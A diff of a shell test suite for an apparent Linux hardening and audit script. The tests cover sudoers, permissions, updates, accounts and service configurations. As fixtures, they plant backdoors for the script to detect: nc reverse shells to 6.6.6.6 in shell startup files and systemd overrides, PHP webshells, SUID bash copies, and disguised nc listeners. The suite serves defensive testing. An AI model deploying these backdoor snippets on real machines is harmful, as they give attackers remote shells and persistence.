@@ -41,6 +41,14 @@ packages)
   if apt-cache show ubuntu-minimal >/dev/null 2>&1; then check "metapackages are not removed without a yes" pkg_installed ubuntu-minimal; fi
   for p in gnome gnome-games task-gnome-desktop cinnamon-desktop-environment mint-meta-core; do check "$p counts as a metapackage" grep -qE "$META_PKG_RE" <<< "$p"; done
   for p in python3-impacket aptitude bash-completion; do check "$p is not mistaken for a protected package" no grep -qE "$PROTECTED_PKG_RE" <<< "$p"; done
+  pkg_installed() { return 0; }; CRITICAL_SERVICES="ssh nfs postgresql"
+  printf '#!/bin/sh\necho "Purg $3 [1]"; echo "Purg nfs-kernel-server [1]"\n' > /fake/apt-get; ( PATH=/fake:$PATH; remove_packages rpcbind ) > /tmp/out </dev/null
+  check "a purge that takes a critical service with it is blocked" out "SKIP.*rpcbind.*nfs-kernel-server"
+  printf '#!/bin/sh\necho "Purg $3 [1]"; echo "Purg postgresql-15 [1]"\n' > /fake/apt-get; ( PATH=/fake:$PATH; remove_packages ssl-cert ) > /tmp/out </dev/null
+  check "...also when its package has a version in the name" out "SKIP.*ssl-cert.*postgresql-15"
+  printf '#!/bin/sh\necho "$*" >> /tmp/apt; echo "Purg $3 [1]"; echo "Purg hydra-gtk [1]"\n' > /fake/apt-get; ( PATH=/fake:$PATH; CRITICAL_SERVICES=""; remove_packages hydra ) > /tmp/out </dev/null
+  check "...but a normal purge is not, also without any critical service" grep -q '^purge.*hydra' /tmp/apt
+  unset -f pkg_installed; load; MODE=apply
   for p in python3 python3.12 apt sudo linux-image-6.8.0-1-generic; do check "$p is protected" grep -qE "$PROTECTED_PKG_RE" <<< "$p"; done
   ;;
 backdoors-mawk|backdoors-gawk)
@@ -85,6 +93,13 @@ sudoers)
   check "an alias with authorized admins keeps working" grep -q '^ADMINS' /etc/sudoers.d/e_alias
   check "...and an unauthorized member is reported" out "HIGH.*'MIX'.*bob"
   rm /etc/sudoers.d/e_alias; mv /tmp/out1 /tmp/out
+  printf 'alice, bob ALL=(ALL) ALL\nbob, mallory ALL=(ALL) /bin/ls\n' > /etc/sudoers.d/f_list
+  printf 'Defaults timestamp_timeout=9999\nDefaults secure_path="/tmp:/usr/bin"\nDefaults rootpw\nDefaults !rootpw\nDefaults timestamp_timeout=15\n' > /etc/sudoers.d/g_def; chmod 440 /etc/sudoers.d/[fg]_*
+  cp /tmp/out /tmp/out1; run 'Comment out unexpected|out of this rule|Sanitize' --apply --only sudoers
+  check "only bob is taken out of 'alice, bob ALL=...'" grep -qx 'alice ALL=(ALL) ALL' /etc/sudoers.d/f_list
+  check "...a list without any admin is disabled" grep -q '^# DISABLED-BY-CCP: bob, mallory' /etc/sudoers.d/f_list
+  check "bad Defaults are disabled, good ones are kept" test "$(grep -v '^#' /etc/sudoers.d/g_def | tr '\n' ';')" = 'Defaults !rootpw;Defaults timestamp_timeout=15;'
+  mv /tmp/out1 /tmp/out
   check "no made-up rules" test "$(grep -c "^\[FIXED\].*rule for 'bob'" /tmp/out)" = 4
   check "visudo accepts the result" visudo -c
   ;;
@@ -97,6 +112,16 @@ permissions)
   check "unusual SUID on a packaged program is reported" out 'Unusual SUID.*/uptime'
   for f in /usr/bin/sudo /usr/bin/passwd /usr/bin/su /usr/bin/mount; do check "$f keeps SUID" test -u "$f"; done
   check "stock SUID/SGID programs are not reported" test "$(grep -cE 'SUID/SGID.*: /' /tmp/out)" = 6
+  mkdir -p /var/www/html/up /home/bob/drop /opt/ok; chmod 777 /var/www/html; chmod 1777 /var/www/html/up /home/bob/drop
+  if mount -t tmpfs tmpfs /mnt 2>/dev/null; then
+    cp /bin/bash /mnt/.rootsh; chmod 4755 /mnt/.rootsh; touch /mnt/ww; chmod 666 /mnt/ww
+  else echo "FAIL (plant) could not mount a file system"; FAILED=1; fi
+  cp /bin/bash /dev/shm/x; chmod 4755 /dev/shm/x
+  run 'Remove SUID|world-writable bit|Take write|sticky' --apply --only permissions
+  for f in /mnt/.rootsh /dev/shm/x; do check "SUID program on another file system: $f" no test -u "$f"; done
+  check "world-writable file on another file system" no test -n "$(find /mnt/ww -perm -0002)"
+  check "nobody else can add files to web and home folders" no su -s /bin/sh nobody -c 'touch /var/www/html/x || touch /var/www/html/up/x || touch /home/bob/drop/x'
+  bash "$S" --undo "$(last_run)" --no-color </dev/null >/dev/null; check "--undo gives the old modes back" test "$(stat -c %a /var/www/html /home/bob/drop | tr '\n' ' ')" = "777 1777 "
   ;;
 users)
   conf ssh 'TestStrong!2026#9'
@@ -135,6 +160,12 @@ passwords)
   check "correct password works after hardening" login 'Good!Pass2026x'
   for _ in 1 2 3 4 5; do login wrong >/dev/null 2>&1; done
   check "locked after 5 wrong passwords" no login 'Good!Pass2026x'
+  run 'NOPE' --audit --only passwords; check "a good lockout is accepted" out 'INFO.*lockout already configured'
+  sed -i -E 's/^deny.*/deny = 9999/; s/^unlock_time.*/unlock_time = 1/' /etc/security/faillock.conf; b="$(cat /etc/pam.d/common-auth)"
+  run 'lockout to' --apply --only passwords
+  check "a useless lockout (deny=9999) is reported" out 'HIGH.*too weak'
+  check "...and repaired" test "$(grep -cE '^(deny = 5|unlock_time = 900)$' /etc/security/faillock.conf)" = 2
+  check "...without other changes in common-auth" test "$b" = "$(cat /etc/pam.d/common-auth)"
   ;;
 web)
   conf "ssh apache2"
@@ -148,6 +179,24 @@ web)
   check "apache config is valid" apache2ctl -t
   bash "$S" --undo "$(last_run)" --no-color </dev/null >/dev/null
   check "--undo restores the vhost" cmp /tmp/before "$L"
+  check "--undo restores the Apache modules" test -e /etc/apache2/mods-enabled/autoindex.load
+  check "...and leaves no dead link" find /etc/apache2 -xtype l -exec false {} +
+  printf '<VirtualHost *:80>\nDocumentRoot /var/www/html\n<Directory /var/www/html>\n Options Indexes\n IndexOptions FancyIndexing\n</Directory>\n</VirtualHost>\n' > /etc/apache2/sites-available/000-default.conf
+  check "(plant) this configuration is valid" apache2ctl -t
+  run 'Apache2' --apply --only apps
+  check "a site that needs mod_autoindex can still start" apache2ctl -t
+  check "...and the rest is hardened" out '^\[FIXED\].*Apache2'
+  run 'Apache2' --apply --only apps
+  sed -i '/IndexOptions/d' /etc/apache2/sites-available/000-default.conf; run 'Apache2' --apply --only apps
+  run 'Apache2' --apply --only apps; check "nothing left to do: no question" no out 'Harden Apache2'
+  sed -i 's/^TraceEnable.*/TraceEnable On/' /etc/apache2/conf-enabled/security.conf; echo 'BogusLine on' >> /etc/apache2/apache2.conf
+  run 'Apache2' --apply --only apps; check "a broken configuration is shown with its error" out 'BogusLine'
+  check "...and the edited files are put back" grep -qx 'TraceEnable On' /etc/apache2/conf-enabled/security.conf
+  mkdir -p /var/www/html; echo '<?php echo `$_GET[c]`; ?>' > /var/www/html/a.php; echo '<?php $_GET["a"]($_GET["b"]); ?>' > /var/www/html/b.php; echo '<?php system($_GET[0]);' > /var/www/html/c.phtml
+  echo '<?php phpinfo(); ?>' > /var/www/html/info.php; echo '<?php $q = "SELECT `id` FROM `t` WHERE x = 1 AND y=\"" . $_GET["y"] . "\""; f($_GET["z"]);' > /var/www/html/ok.php
+  run NOPE --audit --only backdoors
+  for f in a.php b.php c.phtml; do check "webshell $f is found" out "webshell: .*/$f"; done
+  check "phpinfo page is found" out 'WARN.*phpinfo.*info.php'; check "ordinary PHP is not called a webshell" no out '/ok.php'
   ;;
 audit)
   conf "ssh apache2 nginx samba dovecot"
@@ -163,6 +212,13 @@ audit)
   run 'Harden /etc/ssh' --apply --only ssh
   mkdir -p /run/sshd
   check "after apply, sshd really refuses root" grep -qx 'permitrootlogin no' < <(sshd -T)
+  sed -i '/^Match/,$d' /etc/ssh/sshd_config; run 'Harden /etc/ssh' --apply --only ssh
+  run 'Harden /etc/ssh' --apply --only ssh; check "nothing left to do for SSH: no question" no out 'Harden /etc/ssh'
+  printf 'AuthorizedKeysFile /etc/ssh/keys\nDenyUsers bob\nCiphers aes128-cbc,aes256-ctr\n' >> /etc/ssh/sshd_config; run NOPE --audit --only ssh
+  for p in 'AuthorizedKeysFile\): /etc/ssh/keys' "'bob' \(DenyUsers" 'weak ciphers.*aes128-cbc'; do check "audit reports: $p" out "$p"; done
+  rm -rf /run/sshd; echo 'BogusOption yes' >> /etc/ssh/sshd_config; run NOPE --audit --only ssh
+  check "audit shows the error in sshd_config" out 'CRITICAL.*BogusOption'
+  check "...without making /run/sshd" no test -e /run/sshd
   ;;
 updates)
   conf ssh
@@ -171,6 +227,24 @@ updates)
   run 'pentest APT' --apply --only updates
   check "apt can still read its sources" apt-get indextargets
   check "kali is gone from apt" no grep -q kali < <(apt-get indextargets 2>&1)
+  printf 'APT::Periodic::Enable "0";\nAPT::Periodic::Unattended-Upgrade "0";\n' > /etc/apt/apt.conf.d/99zz
+  rm -f /etc/apt/sources.list.d/mix.sources /etc/apt/sources.list.d/k.list; run NOPE --audit --only updates
+  check "audit reports automatic updates that are switched off" out 'HIGH.*Automatic updates are switched off'
+  printf 'Package: firefox\nPin: release *\nPin-Priority: -1\n' > /etc/apt/preferences.d/zz; printf 'Package: snapd\nPin: release a=*\nPin-Priority: -10\n' > /etc/apt/preferences.d/nosnap.pref
+  echo 'Unattended-Upgrade::Package-Blacklist { "openssh-server"; };' > /etc/apt/apt.conf.d/52bl
+  b="$(cat /etc/pam.d/common-auth)"; run 'daily automatic|Remove /etc/apt/pref' --apply --only updates
+  check "they are really on afterwards" test "$(apt-config dump | grep -E '^APT::Periodic::(Enable|Unattended-Upgrade|Update-Package-Lists) ' | grep -c ' "1"')$(apt-config dump | grep -c '^APT::Periodic::Enable "0"')" = 20
+  check "a pin that blocks updates is removed" no test -e /etc/apt/preferences.d/zz
+  check "Mint's own snapd pin is kept" test -e /etc/apt/preferences.d/nosnap.pref
+  check "packages kept out of automatic upgrades are reported" out 'Package-Blacklist\): openssh-server'
+  sed -i -E '/^[[:space:]]*("origin=|"\$\{distro_id)/d' /etc/apt/apt.conf.d/50unattended-upgrades; run NOPE --audit --only updates
+  check "automatic upgrades without a package source are reported" out 'HIGH.*no package source'
+  run 'daily automatic' --apply --only updates; check "...and get the security updates back" out 'FIXED.*daily'
+  mkdir /fake; printf '#!/bin/sh\n[ "$1" = update ] && exit 100\nexit 0\n' > /fake/apt-get; chmod +x /fake/apt-get; (PATH=/fake:$PATH; run 'dist-upgrade' --apply --only updates)
+  check "no 'Completed' after a failed apt-get update" no out 'FIXED.*dist-upgrade'
+  check "nullok in common-auth is not changed without a question" test "$b" = "$(cat /etc/pam.d/common-auth)"
+  printf 'Types: deb\nURIs: http://http.kali.org/kali\nSuites: k\nComponents: main\n\nTypes: deb\nURIs: http://archive.ubuntu.com/ubuntu\nSuites: test-suite\nComponents: universe\n' > /etc/apt/sources.list.d/mix.sources
+  run 'pentest APT' --apply --only updates
   check "the other entry in the same file is kept" grep -q '^URIs: http://archive.ubuntu.com' /etc/apt/sources.list.d/mix.sources
   ;;
 files)
@@ -213,6 +287,17 @@ hooks)
   printf '[Service]\nExecStartPre=/bin/nc -e /bin/sh 6.6.6.6 1\n' > /etc/systemd/system/ssh.service.d/o.conf
   run 'suspicious line' --apply --only backdoors
   check "backdoor in a packaged cron file ($C) is disabled" no grep -qE '^nc ' "$C"
+  for f in /etc/skel/.bashrc /home/bob/.bash_logout /home/bob/.bash_login /etc/ssh/sshrc /etc/X11/Xsession.d/99x /home/bob/.ssh/rc; do mkdir -p "${f%/*}"; echo 'nc -e /bin/sh 6.6.6.6 1 &' >> "$f"; done
+  cp /bin/nc.openbsd /usr/local/lib/sysupdated; cp /bin/nc.openbsd /var/tmp/kworkerd; cp /bin/nc.openbsd /usr/local/lib/web
+  (/usr/local/lib/sysupdated -lk 5555 & /var/tmp/kworkerd -lk 5556 & sleep .5; rm /var/tmp/kworkerd) >/dev/null 2>&1; sleep .5
+  run 'Kill suspicious listening|backdoor script|suspicious line' --apply --only backdoors
+  for f in /etc/skel/.bashrc /home/bob/.bash_logout /home/bob/.bash_login /etc/ssh/sshrc /etc/X11/Xsession.d/99x /home/bob/.ssh/rc; do check "reverse shell in $f is disabled" no grep -q '^nc' "$f"; done
+  check "unpackaged listeners are found" test "$(grep -c 'behind this port belongs to no package' /tmp/out)" = 2
+  check "...stopped" no grep -qE ':555[56] ' <(ss -tlnH)
+  check "...and deleted" no test -e /usr/local/lib/sysupdated
+  setsid bash -c 'while :; do sleep 1; done; bash -i' >/dev/null 2>&1 &
+  sleep .3; run 'Kill PID' --apply --only backdoors; check "a suspicious process can be killed" no pgrep -f 'done; bash -i'
+  printf '[Service]\nExecStartPre=/bin/nc -e /bin/sh 6.6.6.6 1\n' > /etc/systemd/system/ssh.service.d/o.conf; run 'suspicious line' --apply --only backdoors
   check "backdoor in a systemd override is disabled" no grep -qE '^ExecStartPre' /etc/systemd/system/ssh.service.d/o.conf
   ;;
 lockout)
@@ -231,6 +316,9 @@ lockout)
   run NOPE --apply --yes --only sudoers; check "...and while another admin (alice) has none" out 'no password is set for: alice'
   echo 'alice:Good!Pass2026x' | chpasswd -c SHA512; run NOPE --apply --yes --only users,sudoers
   check "with a password, NOPASSWD is removed" no grep -qE '^[^#]*NOPASSWD' /etc/sudoers.d/90-cloud
+  echo 'root:Root!Pass2026x' | chpasswd -c SHA512; echo 'Defaults rootpw' > /etc/sudoers.d/92-r; chmod 440 /etc/sudoers.d/92-r
+  run 'Lock the root' --apply --only users; check "root is not locked while sudo asks for root's password" grep -q '^root:\$' /etc/shadow
+  rm /etc/sudoers.d/92-r; run 'Lock the root' --apply --only users; check "...without that rule it is" grep -q '^root:!' /etc/shadow
   unset SUDO_USER; mkdir -p /run/sshd; /usr/sbin/sshd; printf 'AUTHORIZED_ADMINS="alice"\n' > /root/t.conf
   run NOPE --apply --yes --only firewall
   check "--yes does not close a running SSH without asking" out 'Enforce UFW.*\[y/N\]'
@@ -285,8 +373,89 @@ firewall)
   check "--undo turns UFW off again" grep -q 'Status: inactive' < <(ufw status)
   check "--undo removes the rules" no grep -q '22/tcp' < <(ufw show added)
   ;;
+accounts)
+  for u in carol MAY may peter dave; do useradd -m -s /bin/bash "$u"; done
+  printf '%s:Good!Pass2026x\n' carol peter alice may bob dave | chpasswd -c SHA512; chage -E 0 bob
+  sed -i 's/^carol:x:/carol::/' /etc/passwd; H="$(grep ^dave: /etc/shadow | cut -d: -f2)"; sed -i "s|^dave:x:|dave:$H:|" /etc/passwd
+  printf 'AUTHORIZED_ADMINS="Alice"\nAUTHORIZED_USERS="bob carol may Peter Dave j.doe Kim"\nCRITICAL_SERVICES="ssh"\n' > /root/t.conf
+  check "(plant) carol needs no password" su may -c 'su carol -c true </dev/null'
+  run NOPE --audit --only users
+  check "an empty password field in /etc/passwd is reported" out "CRITICAL.*'carol'.*/etc/passwd"
+  check "a hash in /etc/passwd is reported" out "HIGH.*'dave'.*/etc/passwd"
+  check "MAY is not may" out 'HIGH.*Unauthorized user found: MAY '
+  check "README 'Peter' is the account peter" no out "(user found: peter|'Peter' from README does not exist)"
+  check "...and this is said" out "README says 'Peter', the account is called 'peter'"
+  check "README 'Alice' keeps alice in sudo" no out "'alice' is in group"
+  check "an expired account is reported" out "'bob' has expired"
+  run 'pwconv|Create missing|expiry' --apply --only users
+  check "carol needs a password now" no su may -c 'su carol -c true </dev/null'
+  check "her own password still counts" grep -q '^carol:\$6' /etc/shadow
+  check "dave's hash is only in /etc/shadow" grep -qF "dave:$H:" /etc/shadow
+  check "no password field is left in /etc/passwd" test "$(cut -d: -f2 /etc/passwd | sort -u)" = x
+  for u in j.doe Kim; do check "user $u is created" id "$u"; done
+  check "the expiry date is gone" test -z "$(getent shadow bob | cut -d: -f8)"
+  cat > /tmp/r.html <<'H'
+<html><body><h2>Authorized Administrators and Users</h2><pre><b>Authorized Administrators:</b>
+alice (you)
+	password: abc
+<b>Authorized Users:</b>
+bob
+Steve Rogers (srogers)
+</pre>
+<p>Create a new standard user account named "dfoster" for them. Also make a new user account for new hire: jnewman.</p>
+<p>Do not create any user accounts named hacker. Make sure that bob and alice are in the group "devs".</p>
+<p>Create a group named "inv" and add bob and jnewman to it. Please add the following users: zoe, yan and lia.</p>
+<p>Create a new administrator account called wanda with a secure password. All users must make their account secure: use passwords.</p></body></html>
+H
+  useradd -m -s /bin/bash dfoster
+  python3 "$HERE/drive.py" NOPE -- bash "$S" --no-color --audit --only users --readme /tmp/r.html > /tmp/out 2>&1
+  check "new accounts in the README text are shown" out 'New accounts in text: +dfoster jnewman zoe yan lia \| as administrator: wanda'
+  check "...but not simply accepted" out 'Unauthorized user found: dfoster'
+  check "...with a warning" out "README names 'dfoster' as a new account"
+  check "a line that was not understood is shown" out 'Steve Rogers \(srogers\)'
+  python3 "$HERE/drive.py" 'new standard accounts|Create group|Create missing' -- bash "$S" --no-color --apply --only users --readme /tmp/r.html > /tmp/out 2>&1
+  check "after a yes: jnewman is created" id jnewman
+  check "...dfoster is authorized" no out 'Unauthorized user found: dfoster'
+  check "...wanda (answered no) is not created" no id wanda
+  check "'make sure that ... are in the group' is understood" grep -qw devs < <(id -nG bob)
+  check "a new user can join a new group" grep -qw inv < <(id -nG jnewman)
+  ;;
+configs)
+  conf "ssh nginx mysql samba redis nfs"; load
+  printf 'server {\n  listen 8081;\n  location /api { return 200 "ok"; }\n  location /img/ {\n    alias /var/www/img/;\n  }\n  location /doc {\n    alias /var/www/doc/;\n  }\n}\n' > /etc/nginx/conf.d/app.conf; cp /etc/nginx/conf.d/app.conf /tmp/app
+  sed -i 's/^user .*/user root;/' /etc/nginx/nginx.conf; sed -i '/\[::\]/d' /etc/nginx/sites-available/default   # no IPv6 in some containers
+  mkdir -p /etc/mysql/conf.d /etc/redis; printf '[client]\nuser = root\n[mysqld]\nskip-grant-tables\nlocal_infile=1\nuser=root\nport=3306\n' > /etc/mysql/conf.d/z.cnf
+  sed -i 's/^\[global\]/[global]\n null passwords = yes\n guest account = root/' /etc/samba/smb.conf; printf '[x]\npath=/srv\nwritable=yes\nforce user=root\n' >> /etc/samba/smb.conf
+  printf 'bind 0.0.0.0\nprotected-mode no\n' > /etc/redis/redis.conf
+  run NOPE --audit --only apps
+  for p in 'CRITICAL.*skip-grant-tables' 'HIGH.*user root;' 'HIGH.*Samba gives.*null passwords.*force user' 'HIGH.*Redis has no password'; do check "audit reports: $p" out "$p"; done
+  run 'Harden Nginx|Comment out these|protected-mode' --apply --only apps
+  check "an unrelated nginx location is left alone" grep -q 'location /api {' /etc/nginx/conf.d/app.conf
+  check "the alias traversal is closed" grep -q 'location /doc/ {' /etc/nginx/conf.d/app.conf
+  check "nginx does not run as root" grep -q '^user www-data;' /etc/nginx/nginx.conf
+  check "only the server section of MySQL is changed" test "$(grep -v '^#' /etc/mysql/conf.d/z.cnf | tr '\n' ';')" = '[client];user = root;[mysqld];port=3306;'
+  check "bad Samba lines are off" no grep -qE '^[[:space:]]*(null pass|guest account = root|force user)' /etc/samba/smb.conf
+  check "Redis protected-mode is on" grep -qx 'protected-mode yes' /etc/redis/redis.conf
+  bash "$S" --undo "$(last_run)" --no-color </dev/null >/dev/null; check "--undo restores the nginx site" cmp /tmp/app /etc/nginx/conf.d/app.conf
+  printf '/ *(rw,sync,no_root_squash)\n/srv/x 10.0.0.0/8(rw,sync)\n' > /etc/exports
+  ( pkg_installed() { return 0; }; CRITICAL_SERVICES=nfs; MODE=apply; ask_yes_no() { [[ "$1" == *root_squash* ]]; }; sec_apps ) > /tmp/out 2>&1 </dev/null
+  check "NFS: no_root_squash is replaced" grep -qx '/ \*(rw,sync,root_squash)' /etc/exports
+  check "NFS: export of / to everybody is reported" out 'HIGH.*exports a system folder.*/ \*'
+  mkdir -p /etc/sysctl.d; printf 'kernel.kptr_restrict = 2\nkernel.yama.ptrace_scope = 3\nnet.ipv4.conf.all.rp_filter = 2\n' > /etc/sysctl.d/50-s.conf
+  run 'sysctl settings' --apply --only kernel
+  check "stricter sysctl values are kept" test "$(grep -cE '^kernel\.(kptr_restrict = 2|yama\.ptrace_scope = 3)$' /etc/sysctl.d/50-s.conf /etc/sysctl.d/99-ccp-hardening.conf | cut -d: -f2 | tr '\n' ' ')" = "2 2 "
+  check "...weaker ones are not" no grep -q '^net.*= 2' /etc/sysctl.d/50-s.conf
+  groupadd -f docker; usermod -aG docker bob; mkdir -p /etc/docker; echo '{}' > /etc/docker/daemon.json
+  run "from 'docker'" --apply --only apps; check "bob is out of the docker group" no grep -qw docker < <(id -nG bob)
+  bash "$S" --undo "$(last_run)" --no-color </dev/null >/dev/null; check "...and --undo knows it" grep -qw docker < <(id -nG bob)
+  ( umask 000; run NOPE --audit --only apps ); check "a loose umask does not open the script's own files" find /root/cp-super -perm -0002 ! -type l -exec false {} +
+  ;;
 unit)
   load; MODE=apply
+  ufw() { cat /tmp/ufw; }
+  printf 'Status: active\n\nTo                         Action      From\n--                         ------      ----\n22/tcp                     ALLOW IN    Anywhere\n8080/tcp                   DENY IN     6.6.6.6\n8080                       ALLOW IN    Anywhere\n80/tcp                     DENY IN     Anywhere\n80,443/tcp (Apache Full)   ALLOW IN    Anywhere\n6000:6010/tcp              ALLOW IN    Anywhere\n25/tcp (v6)                ALLOW IN    Anywhere (v6)\n2049/udp                   ALLOW IN    Anywhere\n40000:40100/tcp            LIMIT IN    Anywhere\n' > /tmp/ufw
+  for r in 22/tcp=open 8080/tcp=open 80/tcp=blocked 443/tcp=open 6005/tcp=open 25/tcp= 2049/tcp= 40000:40100/tcp=open; do check "UFW state of ${r%=*} is '${r#*=}'" test "$(ufw_port_state "${r%=*}")" = "${r#*=}"; done
+  unset -f ufw
   is() { [[ "$1" == "$2" ]]; }
   check "normalize_list survives an apostrophe" is "$(normalize_list "don't, vim,,nmap"$'\r\n'"john")" "don't vim nmap john"
   check "normalize_list empty" is "$(normalize_list '')" ""
